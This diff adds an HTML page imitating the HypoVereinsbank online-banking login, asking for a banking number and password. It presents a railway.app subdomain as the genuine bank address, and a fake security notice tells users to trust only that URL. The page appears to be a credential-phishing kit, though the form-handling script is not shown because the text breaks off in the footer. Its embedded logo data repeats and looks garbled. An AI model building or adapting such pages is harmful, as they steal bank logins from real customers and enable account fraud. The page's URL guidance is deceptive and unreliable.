@@ -1,0 +1,438 @@
+<!DOCTYPE html>
+<html lang="de">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="robots" content="noindex">
+<title>HVB Online Banking</title>
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 40 40'%3E%3Ccircle cx='20' cy='20' r='19' fill='%23d8001f'/%3E%3Cpath d='M11 27.5L27 10.5c1.6-1.6 3.5-.9 3.5 1 0 .8-.3 1.5-.9 2.1L13.6 30.1c-1.6 1.6-3.5.9-3.5-1 0-.8.3-1.5.9-2.6z' fill='%23fff'/%3E%3C/svg%3E">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+<style>
+  html,body{margin:0;padding:0;background:#fff;}
+  *{box-sizing:border-box;}
+  :root{--red:#b71c1c;--teal:#33707f;--teal-dark:#2a5d69;--ink:#1c1c1c;--blue:#e3ebee;}
+  body{font-family:'Inter',-apple-system,BlinkMacSystemFont,'Segoe UI',sans-serif;color:var(--ink);background:#fff;}
+  .screen{display:none;background:#fff;}
+  .screen.active{display:block;}
+  header{display:flex;align-items:stretch;justify-content:space-between;background:#fff;border-bottom:1px solid #e3e3e3;height:78px;}
+  .h-left{display:flex;align-items:center;gap:14px;padding:0 20px;}
+  .burger{display:flex;flex-direction:column;gap:7px;background:none;border:none;padding:0;cursor:pointer;}
+  .burger span{display:block;width:36px;height:4px;background:#111;border-radius:2px;}
+  .brand{display:flex;align-items:center;gap:10px;}
+  .logo-img{background-image:url("data:image/jpeg;base64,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");
+    background-size:contain;background-repeat:no-repeat;background-position:center;flex:0 0 auto;}
+  .logo-h{width:42px;height:42px;}
+  .logo-big{width:110px;height:110px;margin:0 auto;}
+  .brand .txt{font-size:26px;font-weight:800;letter-spacing:-.9px;color:#111;}
+  .h-right{background:var(--red);width:96px;display:flex;align-items:center;justify-content:center;cursor:pointer;border:none;}
+  .hero{position:relative;background-color:#eaeaea;
+    background-image:linear-gradient(90deg,#eaeaea 0%,#eaeaea 46%,rgba(234,234,234,.30) 62%,rgba(234,234,234,0) 100%),url('https://images.unsplash.com/photo-1494790108377-be9c29b29330?auto=format&fit=crop&w=1200&q=80');
+    background-size:cover;background-position:right center;padding:44px 0 56px;}
+  .card{background:#fff;max-width:600px;margin:0 0 0 6%;padding:46px 46px 50px;box-shadow:0 2px 22px rgba(0,0,0,.10);}
+  .card h1{font-size:36px;line-height:1.2;font-weight:700;letter-spacing:-.6px;margin:0 0 26px;}
+  .card p{font-size:19px;line-height:1.55;margin:0 0 16px;}
+  .info{display:inline-flex;align-items:center;justify-content:center;width:20px;height:20px;border-radius:50%;background:#1c1c1c;color:#fff;font-size:13px;font-weight:700;font-style:normal;vertical-align:2px;margin-left:4px;flex:0 0 auto;}
+  .urlpill{display:inline-flex;align-items:center;gap:9px;background:#f0f0f0;border-radius:24px;padding:9px 18px;margin:4px 0 22px;color:#8e8e8e;font-size:16px;font-weight:700;max-width:100%;}
+  .urlpill .u{overflow:hidden;text-overflow:ellipsis;white-space:nowrap;}
+  .loginp{font-size:20px;margin:14px 0 34px;}
+  label.fl{display:flex;align-items:center;gap:5px;font-size:19px;font-weight:500;margin:0 0 10px;}
+  input.fi{display:block;width:100%;height:52px;border:1px solid #8d8d8d;background:#fff;font-family:inherit;font-size:18px;color:#111;padding:0 12px;outline:none;margin-bottom:26px;}
+  input.fi:focus{border-color:var(--teal);box-shadow:0 0 0 1px var(--teal);}
+  input.fi.err{border-color:#c62828;box-shadow:0 0 0 1px #c62828;}
+  a.tlink{color:var(--teal);text-decoration:underline;text-underline-offset:3px;text-decoration-thickness:1px;font-size:19px;line-height:1.75;font-weight:500;}
+  a.tlink:hover{color:var(--teal-dark);}
+  .btn-teal{display:inline-block;background:var(--teal);color:#fff;border:none;cursor:pointer;font-family:inherit;font-size:18px;font-weight:600;letter-spacing:1.4px;padding:17px 44px;text-transform:uppercase;margin:26px 0 30px;}
+  .btn-teal:hover{background:var(--teal-dark);}
+  .btn-teal.full{display:block;width:100%;text-align:center;}
+  .card .bold{font-size:19px;font-weight:700;margin:0 0 6px;}
+  .sec{padding:60px 0 0;background:#fff;}
+  .sec h2{font-size:31px;line-height:1.35;font-weight:500;text-align:center;margin:0 auto 40px;max-width:700px;padding:0 24px;letter-spacing:-.2px;color:#1a1a1a;}
+  .accwrap{max-width:900px;margin:0 auto;padding:0 24px;}
+  .acc{border-bottom:1px solid #e6e6e6;}
+  .acc:first-child{border-top:1px solid #e6e6e6;}
+  .acc-head{width:100%;display:flex;align-items:center;justify-content:space-between;gap:24px;background:none;border:none;cursor:pointer;font-family:inherit;text-align:left;padding:28px 0;font-size:21px;font-weight:400;color:#1a1a1a;line-height:1.4;}
+  .acc-head:hover{color:#000;}
+  .plus{flex:0 0 auto;transition:transform .2s ease;}
+  .acc.open .plus{transform:rotate(45deg);}
+  .acc-body{display:none;padding:0 70px 26px 0;}
+  .acc.open .acc-body{display:block;}
+  .acc-body p{margin:0;font-size:17px;line-height:1.65;color:#3a3a3a;}
+  .more{max-width:900px;margin:0 auto;padding:36px 24px 60px;font-size:19px;line-height:1.6;}
+  .more a{color:var(--teal);font-weight:700;text-decoration:underline;text-underline-offset:3px;letter-spacing:.4px;}
+  .help{background:var(--blue);padding:60px 0 66px;}
+  .help h2{font-size:31px;line-height:1.28;font-weight:500;text-align:center;margin:0 auto 40px;max-width:700px;padding:0 24px;letter-spacing:-.2px;}
+  .helpcard{background:#fff;max-width:620px;margin:0 auto;padding:44px 40px 46px;text-align:center;}
+  .helpcard .ico{display:flex;justify-content:center;margin-bottom:26px;}
+  .helpcard h3{font-size:25px;line-height:1.3;font-weight:700;margin:0 0 18px;}
+  .helpcard p{font-size:18px;line-height:1.6;margin:0 0 26px;}
+  .helpcard a{color:var(--teal);font-weight:600;font-size:18px;text-decoration:underline;text-underline-offset:3px;display:inline-flex;align-items:center;gap:8px;}
+  .revoke{background:#f5f5f5;color:#1c1c1c;padding:46px 0 52px;border-top:1px solid #e4e4e4;}
+  .revoke-in{max-width:820px;margin:0 auto;padding:0 24px;}
+  .revoke p{font-size:17px;line-height:1.6;margin:0 0 26px;color:#2e2e2e;}
+  .btn-ghost{display:inline-block;background:#fff;border:1.5px solid #1c1c1c;color:#1c1c1c;font-family:inherit;font-size:15px;font-weight:600;letter-spacing:1.3px;padding:15px 26px;text-transform:uppercase;cursor:pointer;}
+  .btn-ghost:hover{background:#eaeaea;}
+  footer{background:#ededed;color:#1c1c1c;border-top:1px solid #dcdcdc;padding:44px 0 40px;}
+  .flinks{display:flex;flex-direction:column;align-items:center;gap:20px;text-align:center;}
+  .flinks a{color:#1c1c1c;text-decoration:none;font-size:17px;}
+  .flinks a:hover{color:#000;text-decoration:underline;}
+  .partner{display:flex;align-items:center;justify-content:center;gap:22px;margin:40px 0 34px;}
+  .copyright{text-align:center;font-size:17px;color:#2e2e2e;margin-bottom:26px;}
+  .unicredit{display:flex;justify-content:center;}
+  .formwrap{max-width:640px;margin:0 auto;padding:46px 24px 60px;background:#fff;}
+  .formwrap h1{font-size:32px;font-weight:700;letter-spacing:-.5px;margin:0 0 14px;}
+  .formwrap .lead{font-size:18px;line-height:1.55;color:#3a3a3a;margin:0 0 34px;}
+  .row2{display:flex;gap:16px;}
+  .row2 > div{flex:1;}
+  .hint{font-size:14px;color:#767676;margin:-18px 0 24px;}
+  .success{max-width:640px;margin:0 auto;padding:60px 26px 90px;text-align:center;background:#fff;}
+  .success .biglogo{display:flex;justify-content:center;margin-bottom:30px;}
+  .check{width:74px;height:74px;border-radius:50%;background:#e8f0ec;color:#1f7a4d;display:flex;align-items:center;justify-content:center;margin:0 auto 26px;}
+  .success h1{font-size:27px;line-height:1.3;font-weight:700;margin:0 0 14px;}
+  .success p{font-size:18px;line-height:1.6;color:#3a3a3a;margin:0 0 8px;}
+  @media (max-width:700px){
+    .h-left{gap:10px;padding:0 14px;}
+    .brand .txt{font-size:21px;}
+    .logo-h{width:34px;height:34px;}
+    .burger span{width:30px;height:3px;}
+    header{height:68px;}
+    .h-right{width:80px;}
+    .hero{padding:22px 0 30px;background-image:linear-gradient(90deg,#eaeaea 0%,#eaeaea 72%,rgba(234,234,234,.45) 100%),url('https://images.unsplash.com/photo-1494790108377-be9c29b29330?auto=format&fit=crop&w=900&q=80');}
+    .card{margin:0 16px;padding:30px 22px 34px;}
+    .card h1{font-size:27px;}
+    .card p,.loginp{font-size:17px;}
+    label.fl{font-size:17px;}
+    a.tlink{font-size:17px;}
+    .btn-teal{width:100%;padding:16px;text-align:center;}
+    .sec h2,.help h2{font-size:25px;}
+    .acc-head{font-size:18px;padding:24px 0;}
+    .acc-body{padding-right:34px;}
+    .acc-body p,.more,.helpcard p,.formwrap .lead,.success p{font-size:16px;}
+    .helpcard{padding:32px 22px;margin:0 16px;}
+    .row2{flex-direction:column;gap:0;}
+    .urlpill{font-size:14px;}
+    .logo-big{width:88px;height:88px;}
+  }
+</style>
+</head>
+<body>
+
+<section class="screen active" id="s-start">
+  <header>
+    <div class="h-left">
+      <button class="burger" aria-label="Menü"><span></span><span></span><span></span></button>
+      <div class="brand">
+        <div class="logo-img logo-h"></div>
+        <div class="txt">HypoVereinsbank</div>
+      </div>
+    </div>
+    <button class="h-right" aria-label="Online Banking Login" onclick="go('s-form')">
+      <svg width="34" height="32" viewBox="0 0 34 32" fill="none">
+        <path d="M2 3v26" stroke="#fff" stroke-width="3.2" stroke-linecap="round"/>
+        <path d="M9 16h17M19 9l7 7-7 7" stroke="#fff" stroke-width="3.2" stroke-linecap="round" stroke-linejoin="round"/>
+      </svg>
+    </button>
+  </header>
+
+  <div class="hero">
+    <div class="card">
+      <h1>Willkommen im HVB Online Banking</h1>
+      <p>Bitte überprüfen Sie immer die Korrektheit der Browser-URL: <i class="info">i</i></p>
+      <div class="urlpill">
+        <svg width="15" height="19" viewBox="0 0 15 19" fill="none">
+          <rect x="1" y="7.5" width="13" height="10.5" rx="1.6" fill="#8e8e8e"/>
+          <path d="M4 7.5V5.2a3.5 3.5 0 0 1 7 0v2.3" stroke="#8e8e8e" stroke-width="2"/>
+        </svg>
+        <span class="u">my.hypovereinsbank.up.railway.app</span>
+      </div>
+      <p class="loginp">Bitte loggen Sie sich ein.</p>
+
+      <label class="fl" for="dbn">Direct Banking Nummer <i class="info">i</i></label>
+      <input class="fi" id="dbn" type="text" inputmode="numeric" autocomplete="off">
+
+      <label class="fl" for="pin">Passwort <i class="info">i</i></label>
+      <input class="fi" id="pin" type="password" autocomplete="off">
+
+      <div style="margin-top:6px"><a class="tlink" href="#">Zugangsdaten<br>vergessen/gesperrt?</a></div>
+
+      <button class="btn-teal" onclick="zurForm()">Anmelden</button>
+
+      <p class="bold">Sie haben noch kein Online Banking?</p>
+      <p style="margin:0"><a class="tlink" href="#">Hier registrieren Sie sich</a> in wenigen Schritten.</p>
+    </div>
+  </div>
+
+  <div class="sec">
+    <h2>Beachten Sie folgende aktuelle Sicherheitshinweise:</h2>
+    <div class="accwrap">
+      <div class="acc">
+        <button class="acc-head" onclick="toggleAcc(this)">
+          <span>Dez 2026: Bankkarte abholen? Betrug!</span>
+          <svg class="plus" width="52" height="52" viewBox="0 0 52 52" fill="none"><circle cx="26" cy="26" r="23" stroke="#33707f" stroke-width="2"/><path d="M26 15v22M15 26h22" stroke="#33707f" stroke-width="2" stroke-linecap="round"/></svg>
+        </button>
+        <div class="acc-body"><p>Sie erhalten eine Nachricht, dass eine neue Bankkarte an einem Automaten abgeholt werden muss? Prüfen Sie die Absenderadresse und geben Sie Ihre Daten nur auf der offiziellen Seite von HypoVereinsbank ein. Im Zweifel rufen Sie Ihre Filiale an – aber nie unter der Nummer aus der Nachricht.</p></div>
+      </div>
+      <div class="acc">
+        <button class="acc-head" onclick="toggleAcc(this)">
+          <span>Nov 2026: Achtung bei Vinted und eBay/Kleinanzeigen-Verkäufen</span>
+          <svg class="plus" width="52" height="52" viewBox="0 0 52 52" fill="none"><circle cx="26" cy="26" r="23" stroke="#33707f" stroke-width="2"/><path d="M26 15v22M15 26h22" stroke="#33707f" stroke-width="2" stroke-linecap="round"/></svg>
+        </button>
+        <div class="acc-body"><p>Beim Verkauf über Kleinanzeigenportale werden Links zu angeblichen Bezahlseiten verschickt. Dort werden Zugangsdaten und Karteninformationen abgefragt. Rufen Sie die Bezahlfunktion immer selbst über die offizielle App auf und geben Sie niemals TANs an Käufer weiter.</p></div>
+      </div>
+      <div class="acc">
+        <button class="acc-head" onclick="toggleAcc(this)">
+          <span>Aug 2026: Warnung – Phishing-E-Mails im Namen der HVB</span>
+          <svg class="plus" width="52" height="52" viewBox="0 0 52 52" fill="none"><circle cx="26" cy="26" r="23" stroke="#33707f" stroke-width="2"/><path d="M26 15v22M15 26h22" stroke="#33707f" stroke-width="2" stroke-linecap="round"/></svg>
+        </button>
+        <div class="acc-body"><p>Aktuell sind E-Mails im Umlauf, die zu einer angeblichen Aktualisierung Ihrer Kontodaten auffordern. Die Links führen auf gefälschte Seiten. Kontrollieren Sie vor jeder Eingabe die Adresse in der Browserzeile – korrekt ist ausschließlich <strong>my.hypovereinsbank.up.railway.app</strong>.</p></div>
+      </div>
+      <div class="acc">
+        <button class="acc-head" onclick="toggleAcc(this)">
+          <span>Feb 2026: Achtung – Anruf falscher Bankmitarbeiter!</span>
+          <svg class="plus" width="52" height="52" viewBox="0 0 52 52" fill="none"><circle cx="26" cy="26" r="23" stroke="#33707f" stroke-width="2"/><path d="M26 15v22M15 26h22" stroke="#33707f" stroke-width="2" stroke-linecap="round"/></svg>
+        </button>
+        <div class="acc-body"><p>Betrüger melden sich als Mitarbeiter der Bank und berichten von einem angeblichen Betrugsversuch auf Ihrem Konto. Anschließend sollen Sie TANs freigeben oder eine Fernwartungssoftware installieren. Legen Sie auf und rufen Sie selbst unter der offiziellen Servicenummer an.</p></div>
+      </div>
+      <div class="acc">
+        <button class="acc-head" onclick="toggleAcc(this)">
+          <span>Mrz 2025: Vorsicht – Betrügerische Telefonanrufe!</span>
+          <svg class="plus" width="52" height="52" viewBox="0 0 52 52" fill="none"><circle cx="26" cy="26" r="23" stroke="#33707f" stroke-width="2"/><path d="M26 15v22M15 26h22" stroke="#33707f" stroke-width="2" stroke-linecap="round"/></svg>
+        </button>
+        <div class="acc-body"><p>Bei Anrufen mit unterdrückter oder gefälschter Rufnummer ist Vorsicht geboten. Die Bank fragt am Telefon niemals Ihre komplette PIN ab und fordert Sie nicht auf, Geld auf ein „sicheres Konto" zu überweisen.</p></div>
+      </div>
+      <div class="acc">
+        <button class="acc-head" onclick="toggleAcc(this)">
+          <span>Mai 2024: Vorsicht vor (Krypto-)Anlagebetrug!</span>
+          <svg class="plus" width="52" height="52" viewBox="0 0 52 52" fill="none"><circle cx="26" cy="26" r="23" stroke="#33707f" stroke-width="2"/><path d="M26 15v22M15 26h22" stroke="#33707f" stroke-width="2" stroke-linecap="round"/></svg>
+        </button>
+        <div class="acc-body"><p>Angebliche Anlageplattformen locken mit hohen Renditen und persönlicher Betreuung. Nach einer ersten Einzahlung folgen weitere Überweisungen, Auszahlungen werden jedoch blockiert. Prüfen Sie die Plattform in der BaFin-Datenbank, bevor Sie Geld überweisen.</p></div>
+      </div>
+      <div class="acc">
+        <button class="acc-head" onclick="toggleAcc(this)">
+          <span>Mrz 2024: Microsoft-Defender Warnhinweis auf dem PC – Nicht anrufen!</span>
+          <svg class="plus" width="52" height="52" viewBox="0 0 52 52" fill="none"><circle cx="26" cy="26" r="23" stroke="#33707f" stroke-width="2"/><path d="M26 15v22M15 26h22" stroke="#33707f" stroke-width="2" stroke-linecap="round"/></svg>
+        </button>
+        <div class="acc-body"><p>Im Browser erscheint eine Vollbild-Warnung mit Piepton und einer Telefonnummer des „Microsoft-Supports". Es handelt sich fast immer um eine Betrugsseite. Schließen Sie den Browser – erst wenn die Warnung nach einem Neustart bleibt, besteht Handlungsbedarf.</p></div>
+      </div>
+    </div>
+
+    <div class="more">
+      Weitere bekannte Betrugsszenarien finden Sie auf unserer
+      <a href="#">Betrugspräventionsseite&nbsp;<svg width="15" height="15" viewBox="0 0 15 15" fill="none" style="vertical-align:-2px"><path d="M4 11l7-7M5.5 4H11v5.5" stroke="#33707f" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"/></svg></a>
+    </div>
+  </div>
+
+  <div class="help">
+    <h2>Finden Sie hier Hilfestellungen für Ihr HVB Online Banking:</h2>
+    <div class="helpcard">
+      <div class="ico">
+        <svg width="74" height="80" viewBox="0 0 74 80" fill="none">
+          <rect x="2" y="2" width="70" height="76" stroke="#33707f" stroke-width="3"/>
+          <path d="M14 22l6 6 12-12" stroke="#33707f" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"/>
+          <path d="M38 22h20" stroke="#33707f" stroke-width="3" stroke-linecap="round"/>
+          <path d="M14 44l6 6 12-12" stroke="#33707f" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"/>
+          <path d="M38 44h20" stroke="#33707f" stroke-width="3" stroke-linecap="round"/>
+          <path d="M14 66l6 6 12-12" stroke="#33707f" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"/>
+          <path d="M38 66h20" stroke="#33707f" stroke-width="3" stroke-linecap="round"/>
+        </svg>
+      </div>
+      <h3>Ersteinrichtung: Step by Step Anleitung</h3>
+      <p>Unser Welcome Guide erklärt Ihnen die einfache Einrichtung Ihres HVB Online &amp; Mobile Bankings.</p>
+      <a href="#">
+        <svg width="18" height="18" viewBox="0 0 18 18" fill="none"><path d="M9 1v11M4.5 8L9 12.5 13.5 8M2 16.5h14" stroke="#33707f" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"/></svg>
+        Step by Step Anleitung
+      </a>
+    </div>
+  </div>
+
+  <div class="revoke">
+    <div class="revoke-in">
+      <p>Sie möchten einen Vertrag widerrufen? Nutzen Sie dafür bitte unser Online-Formular. Dieses Formular ist nur für den Widerruf vorgesehen. Für Kündigungen nutzen Sie bitte die dafür vorgesehenen Wege.</p>
+      <button class="btn-ghost" onclick="go('s-form')">Vertrag widerrufen ›</button>
+    </div>
+  </div>
+
+  <footer>
+    <div class="flinks">
+      <a href="#">Impressum</a>
+      <a href="#">Rechtliche Hinweise</a>
+      <a href="#">Datenschutz</a>
+      <a href="#">Barrierefreiheit</a>
+      <a href="#">Geschäftsbedingungen &amp; Konditionen</a>
+      <a href="#">Lob &amp; Kritik</a>
+      <a href="#">Whistleblowing &amp; Meldungen i.S.d. LkSG</a>
+      <a href="#">Privatsphäre-Einstellungen</a>
+    </div>
+    <div class="partner">
+      <svg width="150" height="30" viewBox="0 0 150 30" fill="none">
+        <circle cx="15" cy="15" r="14" fill="#d8001f"/>
